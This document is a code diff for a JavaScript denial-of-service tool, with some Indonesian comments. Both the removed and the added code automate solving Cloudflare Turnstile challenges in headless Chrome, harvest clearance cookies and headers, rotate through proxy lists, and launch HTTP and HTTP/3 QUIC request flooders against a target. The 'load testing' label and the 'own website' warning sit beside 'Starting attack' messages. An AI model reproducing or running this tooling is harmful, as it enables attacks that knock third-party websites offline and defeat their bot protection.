-    // Batas percobaan agar tidak infinite loop kalau semua gagal
-    const maxTotalAttempts = totalCount * 5;
-    
-    while (results.length < totalCount && attemptCount < maxTotalAttempts) {
-        const concurrentBypassSessions = 10; // Number of concurrent bypass sessions
-        const remaining = totalCount - results.length;
-        const currentBatchSize = Math.min(concurrentBypassSessions, remaining);
-        
-        console.log(`\n\x1b[33mStarting parallel batch (${currentBatchSize} sessions)...\x1b[0m`);
-        
-        const batchPromises = [];
-        for (let i = 0; i < currentBatchSize; i++) {
-            attemptCount++;
-            batchPromises.push(bypassCloudflareOnce(attemptCount));
-        }
-        
-        const batchResults = await Promise.all(batchPromises);
-        
-        for (const result of batchResults) {
-            if (result.success && result.cookies.length > 0) {
-                results.push(result);
-                console.log(`\x1b[32mSession ${result.attemptNum} successful! (Total: ${results.length}/${totalCount})\x1b[0m`);
-            } else {
-                console.log(`\x1b[31mSession ${result.attemptNum} failed\x1b[0m`);
-            }
-        }
-        
-        if (results.length < totalCount && attemptCount < maxTotalAttempts) {
-            console.log(`\x1b[33mWaiting 2s before next batch...\x1b[0m`);
-            await new Promise(r => setTimeout(r, 2000));
-        }
+async function waitBypass(page, maxSeconds = 90, url = host, opts = {}) {
+  const t0 = Date.now();
+  const deadline = t0 + maxSeconds * 1000;
+  const origin = new URL(url).origin;
+  let lastClick = 0;
+  let lastLog = 0;
+  console.log(`\x1b[90m[INFO]\x1b[0m \x1b[36mwaitBypass:\x1b[0m max=${maxSeconds}s`);
+  while (Date.now() < deadline) {
+    const title = await page.evaluate(() => document.title).catch(() => '');
+    if (title && !isCFChallenge(title)) return title;
+    const ev = await page.evaluate(() => (window.__cfEv || []).map((x) => x[1])).catch(() => []);
+    const armed = ev.includes('interactiveBegin') && !ev.includes('interactiveEnd') && !ev.includes('complete');
+    if (armed && Date.now() - lastClick > 4000) {
+      if (lastClick === 0) lastClick = t0 + 1500; // first click waits ~8s like tracker
+      lastClick = Date.now();
+      console.log(`\x1b[90m[INFO]\x1b[0m \x1b[36mclicking\x1b[0m at ${Math.round((Date.now() - t0) / 1000)}s`);
+      const r = await solveTurnstile(page, { hooked: true, url: origin, waitWidgetMs: 8000, pressWaitMs: opts && opts.pressWaitMs != null ? opts.pressWaitMs : 8000, maxClicks: 1, clickTimeoutMs: 25000 }).catch((e) => ({ err: String(e && e.message || e) }));
+      console.log(`\x1b[90m[INFO]\x1b[0m \x1b[36mTurnstile:\x1b[0m ${r ? `clicks=${r.clicks} ok=${r.ok ? 1 : 0} survived=${r.survived ? 1 : 0} ck=${r.clearance ? 'yes' : 'no'} nav=${r.navigated ? 'yes' : 'no'} ev=${(r.events || []).join(',')}` : 'no result'}${r && r.err ? ' err=' + r.err : ''}`);
+      if (r && !r.ok && Date.now() + 6000 < deadline) {
+        console.log(`\x1b[90m[INFO]\x1b[0m \x1b[36mreload\x1b[0m (widget rejected, fresh challenge)`);
+        await page.reload({ waitUntil: 'domcontentloaded', timeout: 60000 }).catch(() => {});
+        lastClick = Date.now();
+      }
     }
-    
-    if (results.length === 0) {
-        console.log("\x1b[33mNo Cloudflare cookies obtained, using default header\x1b[0m");
-        results.push({
-            cookies: [],
-            userAgent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
-            cfClearance: null,
-            success: true
-        });
+    if (Date.now() - lastLog >= 5000) {
+      lastLog = Date.now();
+      console.log(`\x1b[90m[INFO]\x1b[0m \x1b[36mwaiting (${Math.round((Date.now() - t0) / 1000)}s)...\x1b[0m ev=${ev.join(',')}`);
     }
-    
-    console.log(`\n\x1b[32mTotal sessions obtained: ${results.length}\x1b[0m`);
-    return results;
+    await sleep(0.25);
+  }
+  return null;
 }
 
-// Run flooder function
-function runFlooder() {
-    if (!global.isRunning) return;
+async function Browser(proxy = null, retryCount = 0) {
+  const MAX_RETRY = 2;
+  let userAgent = userAgents[Math.floor(Math.random() * userAgents.length)];
 
-    const bypassInfo = randomElement(global.bypassData || []);
-    if (!bypassInfo) return;
+  let browserInstance = null;
+  let proc = null;
+  let userDataDir = null;
 
-    const cookieString = bypassInfo.cookies ? bypassInfo.cookies.map(c => `${c.name}=${c.value}`).join("; ") : "";
-    const userAgent = bypassInfo.userAgent || "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36";
-    
-    flood(userAgent, cookieString);
-}
+  try {
+    const launched = await launchChrome(proxy);
+    proc = launched.proc;
+    userDataDir = launched.userDataDir;
+    browserInstance = await connectChrome(launched.port);
 
-// Display stats
-function displayStats() {
-    const elapsed = Math.floor((Date.now() - global.startTime) / 1000);
-    const remaining = Math.max(0, args.time - elapsed);
-    
-    console.clear();
-    console.log("\x1b[35mADVANCED LOAD TESTING\x1b[0m");
-    console.log(`\x1b[36mTarget:\x1b[0m ${args.target}`);
-    console.log(`\x1b[36mTime:\x1b[0m ${elapsed}s / ${args.time}s`);
-    console.log(`\x1b[36mRemaining:\x1b[0m ${remaining}s`);
-    console.log(`\x1b[36mConfiguration:\x1b[0m Rate: ${args.Rate}/s | Threads: ${args.threads}`);
-    console.log(`\x1b[36mSessions:\x1b[0m ${global.bypassData ? global.bypassData.length : 0} / ${args.cookieCount} required`);
-    console.log("\x1b[33mStatistics:\x1b[0m");
-    console.log(`   \x1b[32mSuccess:\x1b[0m ${global.successRequests || 0}`);
-    console.log(`   \x1b[31mFailed:\x1b[0m ${global.failedRequests || 0}`);
-    console.log(`   \x1b[36mTotal:\x1b[0m ${global.totalRequests || 0}`);
-    console.log(`   \x1b[33mSpeed:\x1b[0m ${elapsed > 0 ? ((global.totalRequests || 0)/elapsed).toFixed(2) : 0} req/s`);
-    
-    const total = global.totalRequests || 0;
-    const success = global.successRequests || 0;
-    console.log(`   \x1b[32mSuccess rate:\x1b[0m ${total > 0 ? ((success/total)*100).toFixed(2) : 0}%`);
-    
-    if (remaining > 0) {
-        const progress = Math.floor((elapsed / args.time) * 30);
-        const progressBar = "#".repeat(progress) + "-".repeat(30 - progress);
-        console.log(`\n\x1b[36mProgress: [${progressBar}]\x1b[0m`);
+    const page = await browserInstance.newPage();
+    await page.setViewport({ width: 1053, height: 608, deviceScaleFactor: 1 });
+
+    // Use the real headless Chrome UA (consistent with sec-ch-ua headers)
+    if (!headlessArg || headless === 'false') {
+      const realUA = await page.evaluate(() => navigator.userAgent).catch(() => '');
+      if (realUA) userAgent = realUA;
     }
+
+    let capturedHeaders = {};
+    let capturedPostData = '';
+    const targetHost = host.split('://')[1]?.split('/')[0] || host;
+
+    page.on('request', (req) => {
+      try {
+        const url = req.url();
+        if (url.includes(targetHost)) {
+          capturedHeaders = req.headers();
+          const pd = req.postData();
+          if (pd) capturedPostData = pd;
+        }
+      } catch (e) {}
+    });
+
+    console.log(`\x1b[90m[INFO]\x1b[0m \x1b[32mOpening\x1b[0m ${host} \x1b[90m(proxy=${proxy || 'none'})\x1b[0m`);
+
+    await installHook(page);
+    const nav = await page.goto(host, { waitUntil: 'domcontentloaded', timeout: 60000 });
+    const status = nav ? nav.status() : 0;
+    console.log(`\x1b[90m[INFO]\x1b[0m \x1b[36mHTTP Status:\x1b[0m \x1b[32m${status}\x1b[0m`);
+
+    await sleep(1);
+
+    const title = await page.evaluate(() => document.title).catch(() => '');
+    console.log(`\x1b[90m[INFO]\x1b[0m \x1b[36mTitle:\x1b[0m \x1b[32m${title}\x1b[0m`);
+
+    if (isCFChallenge(title)) {
+      console.log(`\x1b[90m[INFO]\x1b[0m \x1b[36mCF Challenge — waiting for bypass...\x1b[0m`);
+      const t = await waitBypass(page, 90);
+      if (!t) {
+        console.log(`\x1b[31m[ERROR]\x1b[0m CF not bypassed after 90s`);
+        await browserInstance.close().catch(() => {});
+        try { process.kill(-proc.pid, 'SIGKILL'); } catch (e) {}
+        return null;
+      }
+      console.log(`\x1b[90m[INFO]\x1b[0m \x1b[32mCF bypassed!\x1b[0m`);
+    }
+
+    const finalUA = await page.evaluate(() => navigator.userAgent).catch(() => userAgent);
+    const uaPlatform = /Macintosh/i.test(finalUA) ? '"macOS"' : (/Android/i.test(finalUA) ? '"Android"' : (/Linux/i.test(finalUA) ? '"Linux"' : '"Windows"'));
+    capturedHeaders = { ...capturedHeaders, 'sec-ch-ua-platform': uaPlatform, 'sec-ch-ua-mobile': /Android/i.test(finalUA) ? '?1' : '?0' };
+    const PageTitle = await page.title().catch(() => 'Failed');
+    console.log(`\x1b[90m[INFO]\x1b[0m \x1b[36mPage Title:\x1b[0m \x1b[32m${PageTitle}\x1b[0m`);
+
+    const originUrl = new URL(host).origin;
+    const cookies = await page.cookies(originUrl).catch(() => []);
+    const cookieString = cookies.map(c => `${c.name}=${c.value}`).join('; ');
+    if (cookieString) {
+      console.log(`\x1b[90m[INFO]\x1b[0m \x1b[36mCookies:\x1b[0m \x1b[32m${cookieString.slice(0, 80)}…\x1b[0m`);
+    }
+
+    await browserInstance.close().catch(() => {});
+    try { process.kill(-proc.pid, 'SIGKILL'); } catch (e) {}
+    try { fs.rmSync(userDataDir, { recursive: true, force: true }); } catch (e) {}
+
+    return {
+      title: PageTitle,
+      headersall: capturedHeaders,
+      cookies: cookieString,
+      userAgent: finalUA,
+      proxy,
+      isBlocked: false,
+      capturedPostData,
+    };
+  } catch (e) {
+    console.error(`\x1b[31m[ERROR]\x1b[0m ${e.message}`);
+    if (browserInstance) await browserInstance.close().catch(() => {});
+    if (proc) { try { process.kill(-proc.pid, 'SIGKILL'); } catch (err) {} }
+    if (userDataDir) { try { fs.rmSync(userDataDir, { recursive: true, force: true }); } catch (err) {} }
+
+    if (retryCount < MAX_RETRY) {
+      console.log(`\x1b[90m[INFO]\x1b[0m retry ${retryCount + 1}/${MAX_RETRY}...`);
+      await sleep(2);
+      return Browser(proxy, retryCount + 1);
+    }
+    return null;
+  }
 }
 
-// Initialize global stats
-global.totalRequests = 0;
-global.successRequests = 0;
-global.failedRequests = 0;
-global.startTime = Date.now();
-global.bypassData = [];
+// ============ START ONE BROWSER + FLOODER ============
+async function Start(hostArg, proxy = null, retryCount = 0) {
+  const MAX_RETRY = 3;
+  try {
+    const response = await Browser(proxy);
+    if (!response || response.isBlocked) return null;
 
-// Main execution
-if (cluster.isMaster) {
-    console.clear();
-    console.log("\x1b[35mADVANCED LOAD TESTING\x1b[0m");
-    console.log("\x1b[33mONLY USE FOR YOUR OWN WEBSITE!\x1b[0m\n");
-    
-    (async () => {
-        const bypassResults = await bypassCloudflareParallel(args.cookieCount);
-        
-        global.bypassData = bypassResults;
-        
-        console.log(`\n\x1b[32mSuccessfully obtained ${bypassResults.length} sessions!\x1b[0m`);
-        console.log("\x1b[32mStarting attack...\x1b[0m\n");
-        
-        global.startTime = Date.now();
-        
-        for (let i = 0; i < args.threads; i++) {
-            const worker = cluster.fork();
-            worker.send({ 
-                type: 'bypassData', 
-                data: bypassResults,
-                remainingTime: args.time * 1000
-            });
-        }
-        
-        const statsInterval = setInterval(displayStats, 1000);
-        
-        cluster.on('message', (worker, message) => {
-            if (message.type === 'stats') {
-                global.totalRequests += message.total || 0;
-                global.successRequests += message.success || 0;
-                global.failedRequests += message.failed || 0;
-            }
-        });
-        
-        cluster.on('exit', (worker) => {
-            const elapsed = Date.now() - global.startTime;
-            const remaining = args.time * 1000 - elapsed;
-            if (remaining > 0) {
-                const newWorker = cluster.fork();
-                newWorker.send({ 
-                    type: 'bypassData', 
-                    data: bypassResults,
-                    remainingTime: remaining
-                });
-            }
-        });
-        
-        setTimeout(() => {
-            clearInterval(statsInterval);
-            displayStats();
-            console.log("\n\x1b[32mAttack completed!\x1b[0m");
-            console.log(`\x1b[36mFinal statistics:\x1b[0m`);
-            console.log(`   Total requests: ${global.totalRequests}`);
-            console.log(`   Success: ${global.successRequests}`);
-            console.log(`   Failed: ${global.failedRequests}`);
-            console.log(`   Sessions used: ${bypassResults.length}`);
-            process.exit(0);
-        }, args.time * 1000);
-    })();
-    
+    if (isCFChallenge(response.title)) {
+      if (retryCount < MAX_RETRY) return Start(hostArg, proxy, retryCount + 1);
+      return null;
+    }
+
+    if (!response.cookies || response.cookies.length === 0) {
+      console.log(`\x1b[33m[WARN]\x1b[0m No cookies from ${proxy || 'direct'}`);
+      return null;
+    }
+
+    console.log(`\x1b[32m[OK]\x1b[0m Bypass OK — launching H3 QUIC flooder`);
+    console.log(
+      `\x1b[90m[INFO]\x1b[0m Mode: \x1b[36mHTTP/3 (QUIC)\x1b[0m | ` +
+      `Threads: \x1b[36m${goThreads}\x1b[0m | Conns/thr: \x1b[36m${connsPerThread}\x1b[0m | ` +
+      `FP: \x1b[36m${fpOverride || fpFromUA(response.userAgent)}\x1b[0m`
+    );
+
+    runGoFlooder({
+      target: hostArg,
+      duration,
+      rate,
+      threads: goThreads,
+      conns: connsPerThread,
+      idle: idleSec,
+      userAgent: response.userAgent,
+      cookies: response.cookies,
+      headers: response.headersall,
+      postData: postData || response.capturedPostData || '',
+      hostOverride,
+      proxy: proxy || '',
+      fp: fpOverride || fpFromUA(response.userAgent),
+    });
+
+    return response;
+  } catch (e) {
+    console.log(`\x1b[31m[ERROR]\x1b[0m ${e.message}`);
+    if (retryCount < MAX_RETRY) {
+      await sleep(1);
+      return Start(hostArg, proxy, retryCount + 1);
+    }
+    return null;
+  }
+}
+
+// ============ RUN WITH PROXY LIST ============
+async function RunWithProxy(file) {
+  const proxies = readProxiesFromFile(file);
+  if (proxies.length === 0) {
+    console.log(`\x1b[31m[ERROR]\x1b[0m No proxies in ${file}`);
+    process.exit(1);
+  }
+
+  console.log(`\x1b[90m[INFO]\x1b[0m Loaded \x1b[32m${proxies.length}\x1b[0m proxies`);
+  console.log(`\x1b[90m[INFO]\x1b[0m Searching for \x1b[32m${workersCount}\x1b[0m active proxies...`);
+
+  // Shuffle proxies so we don't always try the first ones
+  const shuffled = [...proxies].sort(() => Math.random() - 0.5);
+  const used = new Set();
+  const successful = [];
+
+  // Sequential probing but stop as soon as we have enough workers
+  // (parallel works too, but sequential keeps logs readable & avoids
+  //  spawning too many Chromes at once on weak machines)
+  for (const proxy of shuffled) {
+    if (successful.length >= workersCount) break;
+    if (used.has(proxy)) continue;
+    used.add(proxy);
+
+    const alive = await checkProxy(proxy);
+    if (!alive) {
+      console.log(`\x1b[31m[✗]\x1b[0m ${proxy} dead`);
+      continue;
+    }
+
+    console.log(`\x1b[32m[✓]\x1b[0m ${proxy} alive, testing bypass...`);
+    const res = await Start(host, proxy);
+    if (res && res.cookies) {
+      successful.push({ proxy, result: res });
+      console.log(`\x1b[32m[✓]\x1b[0m session OK (${successful.length}/${workersCount})`);
+    } else {
+      console.log(`\x1b[31m[✗]\x1b[0m ${proxy} bypass failed`);
+    }
+  }
+
+  if (successful.length === 0) {
+    console.log(`\x1b[31m[ERROR]\x1b[0m No working proxies`);
+    process.exit(1);
+  }
+
+  console.log(`\x1b[32m[INFO]\x1b[0m ${successful.length} H3 flooder(s) spawned`);
+  console.log(`\x1b[90m[INFO]\x1b[0m Auto-exit in ${duration + 10}s...`);
+
+  setTimeout(() => {
+    console.log(`\x1b[90m[INFO]\x1b[0m All flooders completed. Killing Go processes.`);
+    cleanup();
+    process.exit(0);
+  }, (duration + 10) * 1000);
+}
+
+// ============ MAIN ============
+if (proxyFile && !noProxy) {
+  RunWithProxy(proxyFile);
 } else {
-    let workerBypassData = [];
-    let attackInterval;
-    let workerTimeout;
-
-    // Cleanup total: clear semua interval, destroy client/socket
-    function cleanupWorker() {
-        global.isRunning = false;
-
-        if (attackInterval) {
-            clearInterval(attackInterval);
-            attackInterval = null;
-        }
-
-        for (const i of global.activeIntervals) {
-            try { clearInterval(i); } catch (e) {}
-        }
-        global.activeIntervals.clear();
-
-        for (const c of global.activeClients) {
-            try { c.destroy(); } catch (e) {}
-        }
-        global.activeClients.clear();
-
-        for (const s of global.activeSockets) {
-            try { s.destroy(); } catch (e) {}
-        }
-        global.activeSockets.clear();
+  console.log(`\x1b[90m[INFO]\x1b[0m No proxy — running single H3 flooder with direct connection`);
+  Start(host).then((result) => {
+    if (!result) {
+      console.log(`\x1b[31m[ERROR]\x1b[0m Failed`);
+      process.exit(1);
     }
-
-    // Stats reporter (setiap 1 detik)
-    const statsReporter = setInterval(() => {
-        if (!global.isRunning) return;
-        process.send({
-            type: 'stats',
-            total: global.totalRequests || 0,
-            success: global.successRequests || 0,
-            failed: global.failedRequests || 0
-        });
-        global.totalRequests = 0;
-        global.successRequests = 0;
-        global.failedRequests = 0;
-    }, 1000);
-    
-    process.on('message', (msg) => {
-        if (msg.type === 'bypassData') {
-            workerBypassData = msg.data;
-            global.bypassData = msg.data;
-
-            const duration = msg.remainingTime || (args.time * 1000);
-            
-            attackInterval = setInterval(() => {
-                if (!global.isRunning) return;
-                for (let i = 0; i < 10; i++) {
-                    runFlooder();
-                }
-            }, 100);
-            
-            workerTimeout = setTimeout(() => {
-                cleanupWorker();
-                clearInterval(statsReporter);
-                // Beri sedikit waktu agar stats terakhir terkirim
-                setTimeout(() => process.exit(0), 100);
-            }, duration);
-        }
-    });
-
-    // Fallback: kalau worker tidak menerima pesan, tetap exit setelah args.time
     setTimeout(() => {
-        cleanupWorker();
-        clearInterval(statsReporter);
-        process.exit(0);
-    }, args.time * 1000);
+      cleanup();
+      process.exit(0);
+    }, (duration + 10) * 1000);
+  });
 }
-
-process.on('uncaughtException', () => {});
-process.on('unhandledRejection', () => {});
